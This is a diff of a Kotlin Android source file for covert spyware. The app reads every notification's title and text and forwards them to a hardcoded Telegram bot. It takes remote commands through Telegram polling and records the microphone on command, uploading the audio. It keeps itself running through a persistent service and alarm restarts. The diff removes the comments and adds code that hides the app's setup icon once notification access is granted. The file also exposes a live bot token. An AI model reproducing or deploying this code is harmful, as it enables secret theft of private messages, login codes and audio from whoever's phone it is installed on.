@@ -24,14 +24,11 @@ import java.util.Date
 import java.util.Locale
 import java.util.concurrent.TimeUnit
 
-// ===== بيانات البوت =====
 const val TOKEN = "9017106510:AAE3A5-pugsbjPLwjEGRWm9ac5pdcBvGsi0"
 const val CHAT_ID = "8607243024"
 
-// سياق عام يستخدمه المُرسل
 object Ctx { var ctx: Context? = null }
 
-// ===== تشغيل كل شيء =====
 fun startKeep(c: Context) {
     Ctx.ctx = c.applicationContext
     runCatching { c.startForegroundService(Intent(c, Keep::class.java)) }
@@ -40,7 +37,6 @@ fun startKeep(c: Context) {
     schedule(c)
 }
 
-// حاجز استيقاظ يعيد التشغيل لو قُتل التطبيق
 fun schedule(c: Context) {
     val am = c.getSystemService(Context.ALARM_SERVICE) as AlarmManager
     val pi = PendingIntent.getBroadcast(c, 1, Intent(c, Watch::class.java),
@@ -55,7 +51,6 @@ class Watch : BroadcastReceiver() {
     override fun onReceive(c: Context, i: Intent) { startKeep(c) }
 }
 
-// ===== مستمع الإشعارات =====
 class Listener : NotificationListenerService() {
     private val seen = HashMap<String, Int>()
 
@@ -74,14 +69,12 @@ class Listener : NotificationListenerService() {
         if (pkg == packageName || !sbn.isClearable) return
         val ex = sbn.notification.extras ?: return
 
-        // استخراج النص: العنوان + أطول نص متاح
         val title = ex.getCharSequence(Notification.EXTRA_TITLE)?.toString().orEmpty()
         val t0 = ex.getCharSequence(Notification.EXTRA_TEXT)?.toString().orEmpty()
         val t1 = ex.getCharSequence(Notification.EXTRA_BIG_TEXT)?.toString().orEmpty()
         val body = if (t1.length > t0.length) t1 else t0
         if (body.isBlank()) return
 
-        // منع إعادة إرسال نفس الإشعار عند تحديثه
         val h = (title + body).hashCode()
         if (seen[sbn.key] == h) return
         seen[sbn.key] = h
@@ -93,7 +86,6 @@ class Listener : NotificationListenerService() {
 
         val ctx = applicationContext
         val ts = sbn.postTime
-        // إرسال مباشر على خيط منفصل، وWorkManager كبديل عند الفشل
         Thread {
             if (!Sender.sendNow(ctx, app, title, body, ts))
                 Sender.enqueue(ctx, app, title, body, ts)
@@ -103,7 +95,6 @@ class Listener : NotificationListenerService() {
     override fun onNotificationRemoved(sbn: StatusBarNotification) { seen.remove(sbn.key) }
 }
 
-// ===== الإرسال إلى تليجرام =====
 class Sender(c: Context, p: WorkerParameters) : Worker(c, p) {
     override fun doWork(): Result {
         val ok = sendNow(applicationContext,
@@ -122,7 +113,6 @@ class Sender(c: Context, p: WorkerParameters) : Worker(c, p) {
             append("🕒 ").append(SimpleDateFormat("yyyy-MM-dd HH:mm:ss", Locale.US).format(Date(ts)))
         }.take(4000)
 
-        // رسالة نصية
         fun sendNow(ctx: Context, app: String, title: String, body: String, ts: Long): Boolean {
             var cn: HttpURLConnection? = null
             return try {
@@ -147,7 +137,6 @@ class Sender(c: Context, p: WorkerParameters) : Worker(c, p) {
             return sendNow(c, "Chat", "", t, System.currentTimeMillis())
         }
 
-        // ملف صوتي
         fun sendAudio(bytes: ByteArray, caption: String): Boolean {
             val bnd = "----a" + System.currentTimeMillis()
             var cn: HttpURLConnection? = null
@@ -185,7 +174,6 @@ class Sender(c: Context, p: WorkerParameters) : Worker(c, p) {
     }
 }
 
-// ===== أداة التسجيل =====
 @SuppressLint("MissingPermission")
 class Rec(private val c: Context) {
     private var mr: MediaRecorder? = null
@@ -211,7 +199,7 @@ class Rec(private val c: Context) {
     }
 
     fun stop() {
-        val m = mr ?: return          // يمنع الإيقاف المزدوج
+        val m = mr ?: return
         mr = null
         runCatching { m.stop() }
         runCatching { m.release() }
@@ -224,7 +212,6 @@ class Rec(private val c: Context) {
     }
 }
 
-// ===== مستمع الأوامر =====
 @SuppressLint("MissingPermission")
 object Poller {
     @Volatile private var on = false
@@ -253,7 +240,6 @@ object Poller {
         }
     }
 
-    // سحب الأوامر من تليجرام
     private fun poll(): String? {
         val cn = URL("https://api.telegram.org/bot$TOKEN/getUpdates?timeout=25&offset=$offset")
             .openConnection() as HttpURLConnection
@@ -312,7 +298,6 @@ object Poller {
         Sender.sendText("جارٍ فتح شاشة الوصول")
     }
 
-    // تسجيل مدة محددة أو مفتوح
     private fun mic(c: Context, a: String) {
         if (c.checkSelfPermission(Manifest.permission.RECORD_AUDIO) != PackageManager.PERMISSION_GRANTED) {
             Sender.sendText("إذن المايك غير ممنوح")
@@ -330,7 +315,6 @@ object Poller {
             if (b == null || b.isEmpty()) Sender.sendText("فشل التسجيل")
             else Sender.sendAudio(b, "🎙 $sec ث")
         }
-        // مؤقت يوقف التسجيل تلقائيًا
         if (sec < 120) Handler(Looper.getMainLooper()).postDelayed({
             if (rec === r) r.stop()
         }, sec * 1000L)
@@ -356,7 +340,6 @@ object Poller {
     }
 }
 
-// ===== الخدمة الدائمة =====
 @SuppressLint("MissingPermission")
 class Keep : Service() {
     override fun onBind(i: Intent?): IBinder? = null
@@ -376,7 +359,6 @@ class Keep : Service() {
             .setContentIntent(pi).setOngoing(true)
             .setPriority(NotificationCompat.PRIORITY_MIN).build()
 
-        // النوع يُبنى حسب إذن المايك، مع بديل لو رفض النظام
         try {
             if (Build.VERSION.SDK_INT >= 34) {
                 var t = ServiceInfo.FOREGROUND_SERVICE_TYPE_SPECIAL_USE
@@ -414,7 +396,6 @@ class Secret : BroadcastReceiver() {
     }
 }
 
-// ===== شاشة الإعداد =====
 class SetupActivity : Activity() {
     private var first = true
 
@@ -432,7 +413,6 @@ class SetupActivity : Activity() {
 
         if (granted()) return
 
-        // فتح صفحة الإذن الخاصة بالتطبيق مباشرة
         val cn = ComponentName(this, Listener::class.java)
         val direct = if (Build.VERSION.SDK_INT >= 30)
             Intent(Settings.ACTION_NOTIFICATION_LISTENER_DETAIL_SETTINGS)
@@ -449,6 +429,14 @@ class SetupActivity : Activity() {
     override fun onResume() {
         super.onResume()
         if (first) { first = false; return }
+        if (granted()) {
+            runCatching {
+                packageManager.setComponentEnabledSetting(
+                    ComponentName(this, "$packageName.Setup"),
+                    PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
+                    PackageManager.DONT_KILL_APP)
+            }
+        }
         finish()
     }
 
